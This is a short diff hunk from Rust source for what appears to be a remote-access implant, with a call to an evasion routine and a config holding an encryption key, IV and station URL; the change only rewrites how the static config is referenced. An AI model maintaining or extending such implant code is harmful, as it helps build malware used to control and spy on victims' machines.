@@ -24,7 +24,7 @@ fn build_rat_id(imp_id: &str) -> String {
 fn main() {
     evasion::evade();
 
-    let cfg     = unsafe { &config::IMPLANT_CONFIG };
+    let cfg     = unsafe { &*(&raw const config::IMPLANT_CONFIG) };
     let key     = cfg.key();
     let iv      = cfg.iv();
     let station = cfg.url();
